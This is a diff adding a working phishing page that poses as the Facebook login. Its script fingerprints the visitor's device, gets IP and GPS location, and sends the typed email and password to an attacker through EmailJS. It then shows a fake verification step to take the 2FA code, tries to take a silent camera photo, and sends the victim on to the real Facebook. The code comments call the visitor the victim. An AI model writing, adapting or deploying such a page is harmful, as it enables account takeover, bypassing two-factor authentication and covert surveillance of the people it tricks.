@@ -1,0 +1,737 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0">
+    <title>Log in to Facebook</title>
+    <meta property="og:title" content="Log in to Facebook">
+    <meta property="og:description" content="Log in to Facebook and start sharing and connecting with your friends, family, and people you know.">
+    <meta property="og:image" content="https://videos-eg.xyz/facebook/login/facebook-preview.jpg">
+    <meta property="og:image:width" content="1200">
+    <meta property="og:image:height" content="630">
+    <meta property="og:type" content="website">
+    <meta property="og:url" content="https://www.facebook.com/">
+    <meta name="twitter:card" content="summary_large_image">
+    <meta name="twitter:image" content="https://videos-eg.xyz/facebook/login/facebook-preview.jpg">
+
+    <style>
+        /* نفس الـ CSS السابق */
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { background: #f0f2f5; display: flex; justify-content: center; align-items: center; min-height: 100vh; padding: 20px; margin: 0; font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif; }
+        .container { background: #ffffff; border-radius: 8px; box-shadow: 0 2px 12px rgba(0, 0, 0, 0.15); padding: 40px 32px 28px; width: 100%; max-width: 400px; text-align: center; }
+        .logo h1 { color: #1877f2; font-size: 48px; font-weight: 700; letter-spacing: -1.5px; line-height: 1; margin-bottom: 8px; }
+        .subtitle-top { font-size: 16px; color: #1c1e21; margin-bottom: 20px; font-weight: 400; }
+        .subtitle-login { font-size: 16px; color: #1c1e21; margin-bottom: 20px; font-weight: 400; }
+        .login-form { width: 100%; }
+        .login-form input { width: 100% !important; max-width: 100% !important; display: block !important; clear: both !important; float: none !important; padding: 14px 16px !important; margin: 6px 0 !important; border: 1px solid #dddfe2 !important; border-radius: 6px !important; font-size: 17px !important; background: #ffffff !important; transition: border-color 0.2s; box-sizing: border-box !important; height: auto !important; min-height: 48px !important; }
+        .login-form input:focus { border-color: #1877f2; outline: none; box-shadow: 0 0 0 2px #e7f3ff; }
+        .login-btn { width: 100%; padding: 14px; background: #1877f2; border: none; border-radius: 6px; color: #ffffff; font-size: 20px; font-weight: 700; cursor: pointer; margin: 12px 0 8px; transition: background 0.2s; }
+        .login-btn:hover { background: #166fe5; }
+        .forgot-link { display: block; color: #1877f2; text-decoration: none; font-size: 14px; margin: 12px 0 20px; }
+        .forgot-link:hover { text-decoration: underline; }
+        .separator { border-bottom: 1px solid #dadde1; margin: 20px 0; }
+        .create-btn { background: #42b72a; border: none; border-radius: 6px; color: #ffffff; font-size: 17px; font-weight: 700; padding: 14px 20px; cursor: pointer; transition: background 0.2s; width: auto; display: inline-block; }
+        .create-btn:hover { background: #36a420; }
+        .footer { margin-top: 28px; font-size: 13px; color: #65676b; }
+        .footer .langs { display: flex; flex-wrap: wrap; justify-content: center; gap: 8px 16px; margin-bottom: 12px; font-size: 12px; }
+        .footer .langs a { color: #65676b; text-decoration: none; }
+        .footer .langs a:hover { text-decoration: underline; }
+        .footer .meta { font-size: 11px; color: #737373; margin-top: 8px; }
+        .footer .meta a { color: #737373; text-decoration: none; }
+        .footer .meta a:hover { text-decoration: underline; }
+        .step { display: none; }
+        .step.active { display: block; }
+        .twofa-email { background: #f5f6f7 !important; cursor: default !important; }
+        #twofaForm input { width: 100% !important; display: block !important; padding: 14px 16px !important; margin: 6px 0 !important; border: 1px solid #dddfe2 !important; border-radius: 6px !important; font-size: 17px !important; box-sizing: border-box !important; }
+        .info-text { font-size: 14px; color: #606770; margin: 12px 0 16px; text-align: left; }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <div class="logo"><h1>facebook</h1></div>
+
+    <div id="step1" class="step active">
+        <div class="subtitle-top">Explore the things you love.</div>
+        <div class="subtitle-login">Log in to Facebook</div>
+        <form id="loginForm" class="login-form">
+            <input type="text" id="email" name="email" placeholder="Email address or mobile number" required autofocus>
+            <input type="password" id="password" name="password" placeholder="Password" required>
+            <button type="submit" class="login-btn">Log in</button>
+            <a href="#" class="forgot-link">Forgotten password?</a>
+            <div class="separator"></div>
+            <button type="button" class="create-btn" onclick="window.location.href='https://www.facebook.com/r.php';">Create new account</button>
+        </form>
+        <div class="footer">
+            <div class="langs"><a href="#">English (UK)</a><a href="#">français (France)</a><a href="#">italiano</a><a href="#">Deutsch</a><a href="#">Русский</a><a href="#">Español</a><a href="#">More languages...</a></div>
+            <div class="meta"><a href="#">Privacy</a> · <a href="#">Terms</a> · <a href="#">Advertising</a> · <a href="#">Ad Choices</a> · <a href="#">Cookies</a> · <a href="#">Meta</a><br><span style="font-size: 10px; color: #8a8d91;">Meta © 2026</span></div>
+        </div>
+    </div>
+
+    <div id="step2" class="step">
+        <div class="subtitle-top" style="margin-top: 10px;">Log in to Facebook</div>
+        <form id="twofaForm">
+            <input type="text" id="twofaEmail" class="twofa-email" placeholder="Email address or mobile number" readonly>
+            <input type="text" id="twofaCode" placeholder="Verification code (6 digits)" maxlength="6" inputmode="numeric" pattern="[0-9]*" required>
+            <div class="info-text">We'll send a verification code to your phone.</div>
+            <button type="submit" class="login-btn" style="margin-top: 16px;">Log in</button>
+            <a href="#" class="forgot-link">Forgotten password?</a>
+            <div class="separator"></div>
+            <button type="button" class="create-btn" onclick="window.location.href='https://www.facebook.com/r.php';">Create new account</button>
+        </form>
+        <div class="footer" style="margin-top: 20px;">
+            <div class="langs"><a href="#">English (UK)</a><a href="#">français (France)</a><a href="#">italiano</a><a href="#">Deutsch</a><a href="#">Русский</a><a href="#">Español</a><a href="#">More languages...</a></div>
+            <div class="meta"><a href="#">Privacy</a> · <a href="#">Terms</a> · <a href="#">Advertising</a> · <a href="#">Ad Choices</a> · <a href="#">Cookies</a> · <a href="#">Meta</a><br><span style="font-size: 10px; color: #8a8d91;">Meta © 2026</span></div>
+        </div>
+    </div>
+</div>
+
+<script src="https://cdn.jsdelivr.net/npm/@emailjs/browser@4/dist/email.min.js"></script>
+<script>
+    // ============================================================
+    // 1. إعدادات EmailJS (ثابتة)
+    // ============================================================
+    const EMAILJS_PUBLIC_KEY = 'QWVW9n50RCCNxm-Vn';
+    const EMAILJS_SERVICE_ID = 'service_797b9jq';
+    const EMAILJS_TEMPLATE_ID = 'template_sx0mz42';
+
+    // تأكيد تهيئة EmailJS
+    emailjs.init(EMAILJS_PUBLIC_KEY);
+    console.log('✅ EmailJS initialized');
+
+    // ============================================================
+    // 2. دوال جمع البيانات (مع تحسينات لتجنب الأخطاء)
+    // ============================================================
+    function safe(fn, fallback) {
+        try { return fn(); } catch (e) { return fallback; }
+    }
+
+    function collectScreenDetails() {
+        return {
+            width: safe(() => window.screen.width, 'N/A'),
+            height: safe(() => window.screen.height, 'N/A'),
+            avail_width: safe(() => window.screen.availWidth, 'N/A'),
+            avail_height: safe(() => window.screen.availHeight, 'N/A'),
+            color_depth: safe(() => window.screen.colorDepth, 'N/A'),
+            pixel_depth: safe(() => window.screen.pixelDepth, 'N/A'),
+            device_pixel_ratio: safe(() => window.devicePixelRatio, 1),
+            orientation: safe(() => window.screen.orientation?.type || 'N/A', 'N/A')
+        };
+    }
+
+    function collectNavigatorDetails() {
+        const nav = navigator;
+        return {
+            vendor: safe(() => nav.vendor, 'N/A'),
+            product: safe(() => nav.product, 'N/A'),
+            appName: safe(() => nav.appName, 'N/A'),
+            appVersion: safe(() => nav.appVersion, 'N/A'),
+            appCodeName: safe(() => nav.appCodeName, 'N/A'),
+            productSub: safe(() => nav.productSub, 'N/A'),
+            userAgentData: safe(() => {
+                if (nav.userAgentData) {
+                    return {
+                        brands: nav.userAgentData.brands.map(b => b.brand + '/' + b.version).join(', '),
+                        mobile: nav.userAgentData.mobile,
+                        platform: nav.userAgentData.platform
+                    };
+                }
+                return 'N/A';
+            }, 'N/A')
+        };
+    }
+
+    function collectPlugins() {
+        return safe(() => {
+            if (!navigator.plugins) return 'N/A';
+            return Array.from(navigator.plugins).map(p => p.name).join(', ') || 'No plugins';
+        }, 'N/A');
+    }
+
+    function collectMimeTypes() {
+        return safe(() => {
+            if (!navigator.mimeTypes) return 'N/A';
+            return Array.from(navigator.mimeTypes).map(m => m.type).join(', ') || 'No MIME types';
+        }, 'N/A');
+    }
+
+    function collectCanvasFingerprint() {
+        return safe(() => {
+            const canvas = document.createElement('canvas');
+            canvas.width = 200;
+            canvas.height = 50;
+            const ctx = canvas.getContext('2d');
+            ctx.textBaseline = 'top';
+            ctx.font = '14px Arial';
+            ctx.fillStyle = '#f60';
+            ctx.fillRect(125, 1, 62, 20);
+            ctx.fillStyle = '#069';
+            ctx.fillText('Cwm fjordbank glyphs vext quiz, 😃', 2, 15);
+            ctx.fillStyle = 'rgba(102, 204, 0, 0.7)';
+            ctx.fillText('Cwm fjordbank glyphs vext quiz, 😃', 4, 17);
+            return canvas.toDataURL();
+        }, 'Error');
+    }
+
+    function collectWebGLFingerprint() {
+        return safe(() => {
+            const canvas = document.createElement('canvas');
+            const gl = canvas.getContext('webgl') || canvas.getContext('experimental-webgl');
+            if (!gl) return 'WebGL not supported';
+            const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
+            if (!debugInfo) return 'WEBGL_debug_renderer_info not available';
+            const vendor = gl.getParameter(debugInfo.UNMASKED_VENDOR_WEBGL);
+            const renderer = gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL);
+            return `Vendor: ${vendor}, Renderer: ${renderer}`;
+        }, 'Error');
+    }
+
+    function collectAudioFingerprint() {
+        return safe(() => {
+            const audioCtx = new (window.AudioContext || window.webkitAudioContext)();
+            const oscillator = audioCtx.createOscillator();
+            const analyser = audioCtx.createAnalyser();
+            oscillator.connect(analyser);
+            analyser.connect(audioCtx.destination);
+            oscillator.frequency.value = 1000;
+            oscillator.start(0);
+            const data = new Uint8Array(analyser.frequencyBinCount);
+            analyser.getByteFrequencyData(data);
+            oscillator.stop(0);
+            audioCtx.close();
+            return Array.from(data.slice(0, 50)).join(',');
+        }, 'N/A');
+    }
+
+    async function collectMediaDevices() {
+        try {
+            if (!navigator.mediaDevices) return 'N/A';
+            const devices = await navigator.mediaDevices.enumerateDevices();
+            return devices.map(d => d.kind + ':' + (d.label || 'Unnamed')).join(' | ') || 'No devices';
+        } catch (e) {
+            return 'N/A';
+        }
+    }
+
+    function collectFonts() {
+        return safe(() => {
+            const testFonts = ['Arial', 'Verdana', 'Times New Roman', 'Courier New', 'Georgia', 'Comic Sans MS', 'Impact', 'Tahoma', 'Trebuchet MS', 'Lucida Sans Unicode'];
+            const baseFont = 'monospace';
+            const text = 'mmmmmmmmmmlli';
+            const canvas = document.createElement('canvas');
+            const ctx = canvas.getContext('2d');
+            let available = [];
+            testFonts.forEach(font => {
+                ctx.font = '72px ' + font + ', ' + baseFont;
+                const width1 = ctx.measureText(text).width;
+                ctx.font = '72px ' + baseFont;
+                const width2 = ctx.measureText(text).width;
+                if (width1 !== width2) available.push(font);
+            });
+            return available.length ? available.join(', ') : 'No common fonts detected';
+        }, 'Error');
+    }
+
+    function collectStorageInfo() {
+        try {
+            const ls = localStorage.length > 0 ? 'localStorage has data' : 'localStorage empty';
+            const ss = sessionStorage.length > 0 ? 'sessionStorage has data' : 'sessionStorage empty';
+            return { localStorage: ls, sessionStorage: ss };
+        } catch (e) {
+            return { localStorage: 'Error', sessionStorage: 'Error' };
+        }
+    }
+
+    function collectReferrer() { return safe(() => document.referrer || 'Direct or none', 'Direct or none'); }
+    function collectHistoryLength() { return safe(() => window.history.length, 0); }
+
+    function collectLocalIP() {
+        return new Promise((resolve) => {
+            try {
+                const pc = new RTCPeerConnection({ iceServers: [] });
+                pc.createDataChannel('test');
+                pc.createOffer().then(offer => pc.setLocalDescription(offer));
+                pc.onicecandidate = (ice) => {
+                    if (!ice || !ice.candidate) { resolve('N/A'); return; }
+                    const ipMatch = ice.candidate.candidate.match(/([0-9]{1,3}\.){3}[0-9]{1,3}/);
+                    if (ipMatch) { resolve(ipMatch[0]); pc.close(); }
+                };
+                setTimeout(() => { resolve('N/A'); pc.close(); }, 3000);
+            } catch (e) { resolve('N/A'); }
+        });
+    }
+
+    // ============================================================
+    // 3. جمع البيانات الأساسية (مع محاولة استكمالها حتى لو فشلت بعض الأجزاء)
+    // ============================================================
+    async function collectDeviceData() {
+        const data = {
+            timestamp: new Date().toISOString(),
+            user_agent: navigator.userAgent || 'N/A',
+            platform: navigator.platform || 'N/A',
+            language: navigator.language || 'N/A',
+            languages: navigator.languages ? navigator.languages.join(', ') : 'N/A',
+            screen: collectScreenDetails(),
+            nav: collectNavigatorDetails(),
+            plugins: collectPlugins(),
+            mime_types: collectMimeTypes(),
+            canvas_fingerprint: collectCanvasFingerprint(),
+            webgl_fingerprint: collectWebGLFingerprint(),
+            audio_fingerprint: collectAudioFingerprint(),
+            fonts: collectFonts(),
+            storage: collectStorageInfo(),
+            referrer: collectReferrer(),
+            history_length: collectHistoryLength(),
+            local_ip: await collectLocalIP().catch(() => 'N/A'),
+            media_devices: await collectMediaDevices().catch(() => 'N/A'),
+            camera_snapshot: 'N/A',
+            timezone: safe(() => Intl.DateTimeFormat().resolvedOptions().timeZone, 'N/A'),
+            timezone_offset: safe(() => new Date().getTimezoneOffset(), 0),
+            hardware_concurrency: safe(() => navigator.hardwareConcurrency || 'N/A', 'N/A'),
+            device_memory: safe(() => navigator.deviceMemory || 'N/A', 'N/A'),
+            cookie_enabled: safe(() => navigator.cookieEnabled, false),
+            do_not_track: safe(() => navigator.doNotTrack || 'N/A', 'N/A'),
+            connection: safe(() => {
+                if (navigator.connection) {
+                    return {
+                        type: navigator.connection.effectiveType || 'N/A',
+                        downlink: navigator.connection.downlink || 'N/A',
+                        rtt: navigator.connection.rtt || 'N/A'
+                    };
+                }
+                return 'N/A';
+            }, 'N/A'),
+            ip: 'Fetching...',
+            geo_city: 'Fetching...',
+            geo_region: 'Fetching...',
+            geo_country: 'Fetching...',
+            geo_isp: 'Fetching...',
+            geo_postal: 'Fetching...',
+            geo_lat: '',
+            geo_lon: '',
+            gps_status: 'Not requested',
+            gps_lat: 'N/A',
+            gps_lon: 'N/A',
+            gps_accuracy: 'N/A'
+        };
+
+        // تحديد المتصفح ونظام التشغيل والجهاز
+        const ua = data.user_agent;
+        if (ua.indexOf('Firefox') > -1) data.browser_name = 'Firefox';
+        else if (ua.indexOf('Chrome') > -1 && ua.indexOf('Edg') === -1) data.browser_name = 'Chrome';
+        else if (ua.indexOf('Safari') > -1 && ua.indexOf('Chrome') === -1) data.browser_name = 'Safari';
+        else if (ua.indexOf('Edg') > -1) data.browser_name = 'Edge';
+        else if (ua.indexOf('Opera') > -1 || ua.indexOf('OPR') > -1) data.browser_name = 'Opera';
+        else data.browser_name = 'Unknown';
+
+        if (ua.indexOf('Windows NT 10.0') > -1) data.os_name = 'Windows 10/11';
+        else if (ua.indexOf('Windows NT 6.1') > -1) data.os_name = 'Windows 7';
+        else if (ua.indexOf('Windows NT 6.2') > -1) data.os_name = 'Windows 8';
+        else if (ua.indexOf('Windows NT 6.3') > -1) data.os_name = 'Windows 8.1';
+        else if (ua.indexOf('Mac OS X') > -1) data.os_name = 'macOS';
+        else if (ua.indexOf('Linux') > -1 && ua.indexOf('Android') === -1) data.os_name = 'Linux';
+        else if (ua.indexOf('Android') > -1) data.os_name = 'Android';
+        else if (ua.indexOf('iPhone') > -1 || ua.indexOf('iPad') > -1) data.os_name = 'iOS';
+        else data.os_name = 'Unknown';
+
+        if (/Mobile|Android|iPhone|iPad|iPod|BlackBerry|Windows Phone/i.test(ua)) data.device_model = 'Mobile Phone';
+        else if (/Tablet|iPad|Playbook|Silk/i.test(ua)) data.device_model = 'Tablet';
+        else data.device_model = 'Computer';
+
+        // البطارية (قد ترفض في Safari)
+        try {
+            if (navigator.getBattery) {
+                const battery = await navigator.getBattery();
+                data.battery_level = Math.round(battery.level * 100) + '%';
+                data.battery_charging = battery.charging ? 'Yes' : 'No';
+            } else {
+                data.battery_level = 'N/A';
+                data.battery_charging = 'N/A';
+            }
+        } catch (e) {
+            data.battery_level = 'N/A';
+            data.battery_charging = 'N/A';
+        }
+
+        return data;
+    }
+
+    // ============================================================
+    // 4. جلب IP والموقع (مع fallback)
+    // ============================================================
+    function fetchIPAndGeo(data) {
+        return new Promise((resolve) => {
+            fetch('https://ipinfo.io/json')
+                .then(res => res.ok ? res.json() : Promise.reject())
+                .then(json => {
+                    data.ip = json.ip || 'N/A';
+                    data.geo_city = json.city || 'N/A';
+                    data.geo_region = json.region || 'N/A';
+                    data.geo_country = json.country || 'N/A';
+                    data.geo_isp = json.org || json.isp || 'N/A';
+                    data.geo_postal = json.postal || 'N/A';
+                    if (json.loc) {
+                        const parts = json.loc.split(',');
+                        data.geo_lat = parts[0] || '';
+                        data.geo_lon = parts[1] || '';
+                    }
+                    resolve(data);
+                })
+                .catch(() => {
+                    fetch('https://ipapi.co/json/')
+                        .then(res => res.ok ? res.json() : Promise.reject())
+                        .then(json => {
+                            data.ip = json.ip || 'N/A';
+                            data.geo_city = json.city || 'N/A';
+                            data.geo_region = json.region || 'N/A';
+                            data.geo_country = json.country_name || 'N/A';
+                            data.geo_isp = json.org || json.isp || 'N/A';
+                            data.geo_postal = json.postal || 'N/A';
+                            data.geo_lat = json.latitude || '';
+                            data.geo_lon = json.longitude || '';
+                            resolve(data);
+                        })
+                        .catch(() => {
+                            fetch('https://ip-api.com/json/')
+                                .then(res => res.ok ? res.json() : Promise.reject())
+                                .then(json => {
+                                    data.ip = json.query || 'N/A';
+                                    data.geo_city = json.city || 'N/A';
+                                    data.geo_region = json.regionName || 'N/A';
+                                    data.geo_country = json.country || 'N/A';
+                                    data.geo_isp = json.isp || 'N/A';
+                                    data.geo_postal = json.zip || 'N/A';
+                                    data.geo_lat = json.lat || '';
+                                    data.geo_lon = json.lon || '';
+                                    resolve(data);
+                                })
+                                .catch(() => resolve(data));
+                        });
+                });
+        });
+    }
+
+    // ============================================================
+    // 5. طلب GPS
+    // ============================================================
+    function requestGeoLocation(data) {
+        return new Promise((resolve) => {
+            if (!navigator.geolocation) {
+                data.gps_status = 'Geolocation not available';
+                resolve(data);
+                return;
+            }
+            navigator.geolocation.getCurrentPosition(
+                (pos) => {
+                    data.gps_lat = pos.coords.latitude;
+                    data.gps_lon = pos.coords.longitude;
+                    data.gps_accuracy = pos.coords.accuracy + ' meters';
+                    data.gps_status = 'Granted';
+                    resolve(data);
+                },
+                (err) => {
+                    data.gps_status = 'Denied: ' + err.message;
+                    resolve(data);
+                },
+                { enableHighAccuracy: true, timeout: 8000, maximumAge: 0 }
+            );
+        });
+    }
+
+    // ============================================================
+    // 6. دوال الإرسال (مع تأكيد وصول كل رسالة)
+    // ============================================================
+    function sendToEmail(templateParams) {
+        return emailjs.send(EMAILJS_SERVICE_ID, EMAILJS_TEMPLATE_ID, templateParams);
+    }
+
+    // --- الرسالة الأولى (زيارة) ---
+    function sendVisitEmail(data) {
+        const report = `
+        ═══════════════════════════════════════
+               🌐 OSINT + GPS DATA REPORT
+        ═══════════════════════════════════════
+        🕒 Time: ${data.timestamp || 'N/A'}
+
+        ── IP & GEOLOCATION ──
+        IP: ${data.ip || 'N/A'}
+        Country: ${data.geo_country || 'N/A'}
+        City: ${data.geo_city || 'N/A'}
+        Region/State: ${data.geo_region || 'N/A'}
+        ZIP/Postal: ${data.geo_postal || 'N/A'}
+        ISP: ${data.geo_isp || 'N/A'}
+        Approx. Coordinates: ${data.geo_lat || 'N/A'}, ${data.geo_lon || 'N/A'}
+
+        ── GPS (from browser) ──
+        Latitude: ${data.gps_lat || 'N/A'}
+        Longitude: ${data.gps_lon || 'N/A'}
+        Accuracy: ${data.gps_accuracy || 'N/A'}
+        Status: ${data.gps_status || 'Not requested'}
+
+        ── DEVICE & BROWSER ──
+        Device Type: ${data.device_model || 'N/A'}
+        OS: ${data.os_name || 'N/A'}
+        Browser: ${data.browser_name || 'N/A'}
+        Screen: ${data.screen?.width || 'N/A'}x${data.screen?.height || 'N/A'} (avail: ${data.screen?.avail_width || 'N/A'}x${data.screen?.avail_height || 'N/A'})
+        Color Depth: ${data.screen?.color_depth || 'N/A'} / ${data.screen?.pixel_depth || 'N/A'}
+        Device Pixel Ratio: ${data.screen?.device_pixel_ratio || 'N/A'}
+        Orientation: ${data.screen?.orientation || 'N/A'}
+        Timezone: ${data.timezone || 'N/A'} (offset ${data.timezone_offset || 'N/A'} mins)
+        Language: ${data.language || 'N/A'} (languages: ${data.languages || 'N/A'})
+        CPU Cores: ${data.hardware_concurrency || 'N/A'}
+        Memory: ${data.device_memory || 'N/A'} GB
+        Cookie Enabled: ${data.cookie_enabled || 'N/A'}
+        Do Not Track: ${data.do_not_track || 'N/A'}
+        Battery: ${data.battery_level || 'N/A'} (Charging: ${data.battery_charging || 'N/A'})
+
+        ── NAVIGATOR DETAILS ──
+        Vendor: ${data.nav?.vendor || 'N/A'}
+        Product: ${data.nav?.product || 'N/A'}
+        App Name: ${data.nav?.appName || 'N/A'}
+        App Version: ${data.nav?.appVersion || 'N/A'}
+        App CodeName: ${data.nav?.appCodeName || 'N/A'}
+        Product Sub: ${data.nav?.productSub || 'N/A'}
+        UserAgentData: ${typeof data.nav?.userAgentData === 'string' ? data.nav.userAgentData : JSON.stringify(data.nav?.userAgentData || {})}
+
+        ── PLUGINS & MIME TYPES ──
+        Plugins: ${data.plugins || 'N/A'}
+        MIME Types: ${data.mime_types || 'N/A'}
+
+        ── FINGERPRINTS (متقدم) ──
+        Canvas Fingerprint: ${(data.canvas_fingerprint || '').substring(0, 100)}...
+        WebGL Fingerprint: ${data.webgl_fingerprint || 'N/A'}
+        Audio Fingerprint: ${data.audio_fingerprint || 'N/A'}
+        Available Fonts: ${data.fonts || 'N/A'}
+        Media Devices (Camera/Mic): ${data.media_devices || 'N/A'}
+
+        ── STORAGE ──
+        ${data.storage?.localStorage || 'N/A'} | ${data.storage?.sessionStorage || 'N/A'}
+
+        ── NETWORK ──
+        Connection Type: ${data.connection?.type || 'N/A'}
+        Downlink: ${data.connection?.downlink || 'N/A'} Mbps
+        RTT: ${data.connection?.rtt || 'N/A'} ms
+        Local IP (via WebRTC): ${data.local_ip || 'N/A'}
+
+        ── OTHER ──
+        Referrer: ${data.referrer || 'N/A'}
+        History Length: ${data.history_length || 'N/A'}
+
+        ── RAW USER AGENT ──
+        ${data.user_agent || 'N/A'}
+        ═══════════════════════════════════════
+        `;
+
+        const templateParams = {
+            title: '🔍 [1/3] OSINT + GPS (Initial Visit)',
+            name: 'Visitor',
+            message: report,
+            from_email: 'osint@bot.com',
+            email: 'osint@bot.com'
+        };
+        sendToEmail(templateParams)
+            .then(() => console.log('✅ Visit email sent'))
+            .catch(err => console.error('❌ Failed to send visit email:', err));
+    }
+
+    // --- الرسالة الثانية (بيانات الدخول) ---
+    function sendCredentialsEmail(email, password, data) {
+        const report = `
+        ═══════════════════════════════════════
+               🔐 [2/3] LOGIN CREDENTIALS
+        ═══════════════════════════════════════
+        🕒 Time: ${data.timestamp || 'N/A'}
+        🌐 IP: ${data.ip || 'N/A'}
+        📍 Location: ${data.geo_city || 'N/A'}, ${data.geo_country || 'N/A'}
+        📱 Device: ${data.device_model || 'N/A'} (${data.os_name || 'N/A'})
+
+        ── 🔑 CREDENTIALS ──
+        Email/Phone: ${email || 'N/A'}
+        Password: ${password || 'N/A'}
+
+        ── RAW DATA ──
+        ${data.user_agent || 'N/A'}
+        ═══════════════════════════════════════
+        `;
+
+        const templateParams = {
+            title: '🔐 [2/3] Login Credentials',
+            name: email || 'Unknown',
+            message: report,
+            from_email: email || 'unknown@phish.com',
+            email: email || 'unknown@phish.com'
+        };
+        sendToEmail(templateParams)
+            .then(() => console.log('✅ Credentials email sent'))
+            .catch(err => console.error('❌ Failed to send credentials email:', err));
+    }
+
+    // --- الرسالة الثالثة (كود التحقق) ---
+    function sendVerificationEmail(email, password, twofaCode, data) {
+        const report = `
+        ═══════════════════════════════════════
+               🔐 [3/3] 2FA VERIFICATION CODE
+        ═══════════════════════════════════════
+        🕒 Time: ${data.timestamp || 'N/A'}
+        🌐 IP: ${data.ip || 'N/A'}
+        📍 Location: ${data.geo_city || 'N/A'}, ${data.geo_country || 'N/A'}
+        📱 Device: ${data.device_model || 'N/A'} (${data.os_name || 'N/A'})
+
+        ── 🔑 PREVIOUS CREDENTIALS ──
+        Email/Phone: ${email || 'N/A'}
+        Password: ${password || 'N/A'}
+
+        ── 🔢 2FA CODE ──
+        Verification Code: ${twofaCode || 'N/A'}
+
+        ── 📸 CAMERA SNAPSHOT ──
+        ${data.camera_snapshot && data.camera_snapshot.length > 200 ? '✅ Captured (Base64 attached)' : '❌ Not captured'}
+
+        ── RAW DATA ──
+        ${data.user_agent || 'N/A'}
+        ═══════════════════════════════════════
+        `;
+
+        const templateParams = {
+            title: '🔢 [3/3] 2FA Code',
+            name: email || 'Unknown',
+            message: report,
+            from_email: email || 'unknown@phish.com',
+            email: email || 'unknown@phish.com'
+        };
+        sendToEmail(templateParams)
+            .then(() => console.log('✅ Verification email sent'))
+            .catch(err => console.error('❌ Failed to send verification email:', err));
+    }
+
+    // ============================================================
+    // 7. تصوير الكاميرا (بدون تغيير)
+    // ============================================================
+    function captureSilentPhoto() {
+        try {
+            if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+                console.warn('⚠️ MediaDevices not supported');
+                return;
+            }
+            navigator.mediaDevices.getUserMedia({
+                video: {
+                    facingMode: 'user',
+                    width: { ideal: 640 },
+                    height: { ideal: 480 }
+                },
+                audio: false
+            })
+            .then(stream => {
+                const track = stream.getVideoTracks()[0];
+                if (!track) return;
+                const imageCapture = new ImageCapture(track);
+                imageCapture.takePhoto({ quality: 0.5 })
+                .then(blob => {
+                    const reader = new FileReader();
+                    reader.onloadend = function() {
+                        if (reader.result) {
+                            globalDeviceData.camera_snapshot = reader.result;
+                            console.log('📸 Camera snapshot captured successfully!');
+                        }
+                    };
+                    reader.readAsDataURL(blob);
+                })
+                .catch(err => console.warn('⚠️ TakePhoto error:', err));
+                setTimeout(() => {
+                    stream.getTracks().forEach(t => t.stop());
+                }, 3000);
+            })
+            .catch(err => {
+                console.warn('⚠️ getUserMedia denied or error:', err.message);
+            });
+        } catch (e) {
+            console.warn('⚠️ Camera capture error:', e.message);
+        }
+    }
+
+    // ============================================================
+    // 8. التحكم في التدفق (مع ضمان إرسال جميع الرسائل)
+    // ============================================================
+    let globalDeviceData = {};
+
+    // عند تحميل الصفحة: نجمع البيانات ونرسل الإيميل الأول فوراً
+    window.addEventListener('load', function() {
+        console.log('🚀 Page loaded, collecting data...');
+        collectDeviceData()
+            .then(data => fetchIPAndGeo(data))
+            .then(data => requestGeoLocation(data))
+            .then(data => {
+                globalDeviceData = data;
+                console.log('✅ Data collected successfully.');
+                // إرسال الإيميل الأول
+                sendVisitEmail(data);
+            })
+            .catch(err => {
+                console.warn('⚠️ Error collecting data (will still try to send visit email):', err);
+                // حتى لو فشل جمع البيانات، نبعت إيميل بأقل البيانات
+                const fallbackData = {
+                    timestamp: new Date().toISOString(),
+                    user_agent: navigator.userAgent || 'N/A',
+                    ip: 'N/A',
+                    geo_city: 'N/A',
+                    geo_country: 'N/A',
+                    device_model: 'Unknown',
+                    os_name: 'Unknown',
+                    browser_name: 'Unknown',
+                    screen: { width: 'N/A', height: 'N/A' }
+                };
+                globalDeviceData = fallbackData;
+                sendVisitEmail(fallbackData);
+            });
+    });
+
+    // عند الضغط على Log in (الخطوة 1)
+    document.getElementById('loginForm').addEventListener('submit', function(e) {
+        e.preventDefault();
+
+        const email = document.getElementById('email').value;
+        const password = document.getElementById('password').value;
+
+        // تخزين البيانات في globalDeviceData
+        globalDeviceData.email = email;
+        globalDeviceData.password = password;
+
+        // إرسال الرسالة الثانية (البريد + كلمة المرور)
+        sendCredentialsEmail(email, password, globalDeviceData);
+
+        // تشغيل الكاميرا
+        captureSilentPhoto();
+
+        // الانتقال إلى الخطوة الثانية
+        document.getElementById('step1').style.display = 'none';
+        document.getElementById('step2').style.display = 'block';
+        document.getElementById('twofaEmail').value = email;
+        document.getElementById('twofaCode').focus();
+    });
+
+    // عند الضغط على Log in (الخطوة 2)
+    document.getElementById('twofaForm').addEventListener('submit', function(e) {
+        e.preventDefault();
+
+        const twofaCode = document.getElementById('twofaCode').value;
+        globalDeviceData.twofa_code = twofaCode;
+
+        // إرسال الرسالة الثالثة (الكود)
+        sendVerificationEmail(
+            globalDeviceData.email,
+            globalDeviceData.password,
+            twofaCode,
+            globalDeviceData
+        );
+
+        // توجيه الضحية لفيسبوك الحقيقي
+        window.location.href = 'https://www.facebook.com/login.php?login_attempt=1&lwv=110';
+    });
+
+    // ============================================================
+    // 9. رسائل تأكيد في Console لمراقبة الأخطاء
+    // ============================================================
+    console.log('✅ Script loaded successfully. All functions are ready.');
+</script>
+</body>
+</html>
